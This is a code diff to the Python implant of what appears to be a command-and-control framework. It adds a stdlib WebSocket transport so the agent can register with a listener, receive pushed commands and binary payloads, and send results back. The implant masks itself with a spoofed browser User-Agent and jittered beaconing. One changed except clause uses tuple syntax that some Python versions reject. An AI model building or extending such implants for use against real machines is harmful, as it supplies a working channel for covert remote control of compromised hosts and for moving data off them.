@@ -1,6 +1,8 @@
+import base64
 import ctypes
 import email
 import getpass
+import hashlib
 import json
 import locale
 import logging  # DEBUG
@@ -8,12 +10,14 @@ import os
 import platform
 import random
 import socket
+import struct
 import time
 import urllib.error
 import urllib.request
 import uuid
 from email import policy
 
+TRANSPORT = "http"
 REMOTE_HOST = "127.0.0.1"
 REMOTE_PORT = 1337
 SLEEP_TIME = 1.0
@@ -21,6 +25,7 @@ SLEEP_TIME_JITTER = 0.5
 TASKS_URL_PATHS = ["/tasks"]
 RESULTS_URL_PATHS = ["/results"]
 REGISTRATION_URL_PATHS = ["/register"]
+WS_URL_PATHS = ["/ws"]
 EXTRA_HEADERS = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:146.0)"}
 AGENT_TYPE = "eula_multi"
 
@@ -375,6 +380,284 @@ class Connection:
             "payload byte(s)"  # DEBUG
         )  # DEBUG
 
+    def close(self):
+        self._agent_id = None
+
+
+class WSConnection:
+    """Minimal stdlib RFC 6455 WebSocket client matching Connection's interface."""
+
+    is_push = True
+    _WS_GUID = "258EAFA5-E914-47DA-95CA-C5AB0DC85B11"
+
+    def __init__(
+        self,
+        remote_host,
+        remote_port,
+        sleep_time,
+        sleep_time_jitter,
+        ws_url_paths,
+        extra_headers=None,
+    ):
+        self.remote_host = remote_host
+        self.remote_port = remote_port
+        self.sleep_time = sleep_time
+        self.sleep_time_jitter = sleep_time_jitter
+        self.ws_url_paths = ws_url_paths
+        self.extra_headers = (
+            dict(EXTRA_HEADERS) if extra_headers is None else dict(extra_headers)
+        )
+        self._sock = None
+        self._buf = bytearray()
+        self._agent_id = None
+
+    def close(self):
+        self._agent_id = None
+        self._buf = bytearray()
+        if self._sock is not None:
+            try:
+                self._send_frame(0x8, b"")
+            except OSError:
+                pass
+            try:
+                self._sock.close()
+            except OSError:
+                pass
+            self._sock = None
+
+    def _recv_exact(self, n):
+        while len(self._buf) < n:
+            chunk = self._sock.recv(max(4096, n - len(self._buf)))
+            if not chunk:
+                raise ConnectionResetError("WebSocket connection closed by listener")
+            self._buf.extend(chunk)
+        out = bytes(self._buf[:n])
+        del self._buf[:n]
+        return out
+
+    def _connect(self):
+        self.close()
+        host = self.remote_host.strip("[]")
+        sock = socket.create_connection((host, self.remote_port), timeout=30)
+        sock.settimeout(None)
+        self._sock = sock
+        self._buf = bytearray()
+
+        ws_path = random.choice(self.ws_url_paths)
+        ws_key = base64.b64encode(os.urandom(16)).decode("ascii")
+        host_header = (
+            f"[{host}]:{self.remote_port}"
+            if ":" in host
+            else f"{host}:{self.remote_port}"
+        )
+        reserved = {
+            "host",
+            "upgrade",
+            "connection",
+            "sec-websocket-key",
+            "sec-websocket-version",
+        }
+        headers = [
+            f"GET {ws_path} HTTP/1.1",
+            f"Host: {host_header}",
+            "Upgrade: websocket",
+            "Connection: Upgrade",
+            f"Sec-WebSocket-Key: {ws_key}",
+            "Sec-WebSocket-Version: 13",
+        ]
+        for k, v in self.extra_headers.items():
+            if k.lower() not in reserved:
+                headers.append(f"{k}: {v}")
+        request_bytes = ("\r\n".join(headers) + "\r\n\r\n").encode("utf-8")
+        sock.sendall(request_bytes)
+
+        # Read HTTP upgrade response headers.
+        sock.settimeout(30)
+        while b"\r\n\r\n" not in self._buf:
+            chunk = sock.recv(4096)
+            if not chunk:
+                self.close()
+                raise ConnectionResetError("WebSocket handshake closed before headers")
+            self._buf.extend(chunk)
+        sock.settimeout(None)
+
+        header_end = self._buf.index(b"\r\n\r\n")
+        raw_headers = bytes(self._buf[:header_end]).decode("latin-1")
+        del self._buf[: header_end + 4]
+
+        header_lines = raw_headers.split("\r\n")
+        status_parts = header_lines[0].split(" ", 2)
+        if len(status_parts) < 2 or status_parts[1] != "101":
+            self.close()
+            raise ConnectionError(f"WebSocket handshake failed: {header_lines[0]}")
+
+        resp_headers = {}
+        for line in header_lines[1:]:
+            if ":" in line:
+                k, v = line.split(":", 1)
+                resp_headers[k.strip().lower()] = v.strip()
+
+        expected_accept = base64.b64encode(
+            hashlib.sha1((ws_key + self._WS_GUID).encode("ascii")).digest()
+        ).decode("ascii")
+        if resp_headers.get("sec-websocket-accept") != expected_accept:
+            self.close()
+            raise ConnectionError("Invalid Sec-WebSocket-Accept from listener")
+
+    def _send_frame(self, opcode, payload):
+        if self._sock is None:
+            raise ConnectionResetError("WebSocket is not connected")
+        length = len(payload)
+        header = bytearray([0x80 | (opcode & 0x0F)])
+        if length < 126:
+            header.append(0x80 | length)
+        elif length < 65536:
+            header.append(0x80 | 126)
+            header.extend(struct.pack(">H", length))
+        else:
+            header.append(0x80 | 127)
+            header.extend(struct.pack(">Q", length))
+
+        mask = os.urandom(4)
+        header.extend(mask)
+        masked = bytes(b ^ mask[i & 3] for i, b in enumerate(payload))
+        self._sock.sendall(bytes(header) + masked)
+
+    def _recv_message(self):
+        if self._sock is None:
+            raise ConnectionResetError("WebSocket is not connected")
+        msg_opcode = None
+        fragments = bytearray()
+        while True:
+            b0, b1 = self._recv_exact(2)
+            fin = bool(b0 & 0x80)
+            opcode = b0 & 0x0F
+            masked = bool(b1 & 0x80)
+            length = b1 & 0x7F
+            if length == 126:
+                length = struct.unpack(">H", self._recv_exact(2))[0]
+            elif length == 127:
+                length = struct.unpack(">Q", self._recv_exact(8))[0]
+
+            mask_key = self._recv_exact(4) if masked else None
+            payload = self._recv_exact(length) if length else b""
+            if mask_key is not None:
+                payload = bytes(b ^ mask_key[i & 3] for i, b in enumerate(payload))
+
+            if opcode == 0x9:  # Ping
+                self._send_frame(0xA, payload)
+                continue
+            if opcode == 0xA:  # Pong
+                continue
+            if opcode == 0x8:  # Close
+                self.close()
+                raise ConnectionResetError("WebSocket closed by listener")
+
+            if opcode != 0x0:
+                msg_opcode = opcode
+                fragments = bytearray(payload)
+            else:
+                fragments.extend(payload)
+
+            if fin:
+                return msg_opcode, bytes(fragments)
+
+    def register_with_listener(self, agent_data):
+        self._connect()
+        self._send_frame(0x1, json.dumps(agent_data).encode("utf-8"))
+        opcode, data = self._recv_message()
+        if opcode != 0x1:
+            self.close()
+            raise ConnectionError("Unexpected non-text registration response")
+        agent_id = json.loads(data.decode("utf-8"))["agent_id"]
+        self._agent_id = agent_id
+        return agent_id
+
+    def _get_task_message_from_listener(self):
+        if self._agent_id is None or self._sock is None:
+            raise ConnectionResetError("Agent not registered with listener")
+        opcode, data = self._recv_message()
+        if opcode == 0x1:
+            task_message_json = json.loads(data.decode("utf-8"))
+            payload = None
+        elif opcode == 0x2:
+            if len(data) < 4:
+                raise ValueError("Binary WebSocket message missing JSON length prefix")
+            json_len = struct.unpack(">I", data[:4])[0]
+            task_message_json = json.loads(data[4 : 4 + json_len].decode("utf-8"))
+            payload = data[4 + json_len :]
+        else:
+            raise ValueError(f"Unexpected WebSocket opcode: {opcode}")
+
+        logging.debug("WS RECV %s", task_message_json)  # DEBUG
+        if "command" in task_message_json and "arguments" in task_message_json:
+            return TaskLaunchMessage(
+                task_message_json["task_id"],
+                task_message_json["command"],
+                task_message_json["arguments"],
+                task_message_json["data"],
+                payload,
+            )
+        return TaskInputMessage(
+            task_message_json["task_id"],
+            task_message_json["data"],
+            payload,
+        )
+
+    def get_task_message_from_listener(self):
+        return self._get_task_message_from_listener()
+
+    def get_task_launch_message_from_listener(self):
+        while True:
+            task_message = self._get_task_message_from_listener()
+            if isinstance(task_message, TaskLaunchMessage):
+                return task_message
+            logging.warning(  # DEBUG
+                f"Ignoring stray {type(task_message).__name__} for task "  # DEBUG
+                f"{task_message.task_id} while waiting for a launch message"  # DEBUG
+            )  # DEBUG
+
+    def get_task_input_message_from_listener(self, expected_task_id=None):
+        while True:
+            task_message = self._get_task_message_from_listener()
+            if isinstance(task_message, TaskLaunchMessage):
+                raise TaskPreemptedError(task_launch_message=task_message)
+            if (
+                expected_task_id is not None
+                and task_message.task_id != expected_task_id
+            ):
+                logging.warning(  # DEBUG
+                    f"Ignoring stray TaskInputMessage for task {task_message.task_id} "  # DEBUG
+                    f"while running {expected_task_id}"  # DEBUG
+                )  # DEBUG
+                continue
+            return task_message
+
+    def post_task_message_to_listener(
+        self, task_id, success, message="", data=None, payload=None
+    ):
+        if data is None:
+            data = {}
+        if self._agent_id is None or self._sock is None:
+            raise ConnectionResetError("Agent not registered with listener")
+
+        task_output_message_json = {
+            "task_id": task_id,
+            "success": success,
+            "message": message,
+            "data": data,
+        }
+        json_bytes = json.dumps(task_output_message_json).encode("utf-8")
+        if payload is None:
+            self._send_frame(0x1, json_bytes)
+        else:
+            frame = struct.pack(">I", len(json_bytes)) + json_bytes + payload
+            self._send_frame(0x2, frame)
+        logging.debug(  # DEBUG
+            f"WS SEND {task_output_message_json} {len(payload) if payload else 0} "  # DEBUG
+            "payload byte(s)"  # DEBUG
+        )  # DEBUG
+
 
 class Agent:
     def __init__(
@@ -444,7 +727,7 @@ class Agent:
                     try:
                         self.connection.register_with_listener(agent_data=agent_data)
                         break
-                    except urllib.error.URLError:
+                    except urllib.error.URLError, OSError:
                         self._sleep()
 
                 pending_launch = None
@@ -467,6 +750,10 @@ class Agent:
                         logging.error(exc, exc_info=exc)  # DEBUG
                         self._sleep()
                         continue
+                    except OSError as exc:
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                        self._sleep()
+                        break
 
                     disconnect = False
                     command = task_launch_message.command
@@ -502,6 +789,9 @@ class Agent:
                     except urllib.error.URLError as exc:
                         logging.error(exc, exc_info=exc)  # DEBUG
                         pass
+                    except OSError as exc:
+                        logging.error(exc, exc_info=exc)  # DEBUG
+                        break
                     except Exception as exc:
                         logging.error(exc, exc_info=exc)  # DEBUG
                         try:
@@ -524,9 +814,16 @@ class Agent:
                         except urllib.error.URLError as post_exc:
                             logging.error(post_exc, exc_info=post_exc)  # DEBUG
                             pass
+                        except OSError as post_exc:
+                            logging.error(post_exc, exc_info=post_exc)  # DEBUG
+                            break
                     if disconnect:
+                        close_fn = getattr(self.connection, "close", None)
+                        if close_fn is not None:
+                            close_fn()
                         break
-                    self._sleep()
+                    if not getattr(self.connection, "is_push", False):
+                        self._sleep()
             except Exception as exc:
                 logging.error(exc, exc_info=exc)  # DEBUG
                 self._sleep()
@@ -534,15 +831,25 @@ class Agent:
 
 def main():
     logging.basicConfig(level=logging.DEBUG)  # DEBUG
-    connection = Connection(
-        remote_host=REMOTE_HOST,
-        remote_port=REMOTE_PORT,
-        sleep_time=SLEEP_TIME,
-        sleep_time_jitter=SLEEP_TIME_JITTER,
-        tasks_url_paths=TASKS_URL_PATHS,
-        results_url_paths=RESULTS_URL_PATHS,
-        registration_url_paths=REGISTRATION_URL_PATHS,
-    )
+    if TRANSPORT == "ws":
+        connection = WSConnection(
+            remote_host=REMOTE_HOST,
+            remote_port=REMOTE_PORT,
+            sleep_time=SLEEP_TIME,
+            sleep_time_jitter=SLEEP_TIME_JITTER,
+            ws_url_paths=WS_URL_PATHS,
+            extra_headers=EXTRA_HEADERS,
+        )
+    else:
+        connection = Connection(
+            remote_host=REMOTE_HOST,
+            remote_port=REMOTE_PORT,
+            sleep_time=SLEEP_TIME,
+            sleep_time_jitter=SLEEP_TIME_JITTER,
+            tasks_url_paths=TASKS_URL_PATHS,
+            results_url_paths=RESULTS_URL_PATHS,
+            registration_url_paths=REGISTRATION_URL_PATHS,
+        )
     module_loader = ModuleLoader()
     agent = Agent(connection=connection, module_loader=module_loader)
     agent.run_agent()
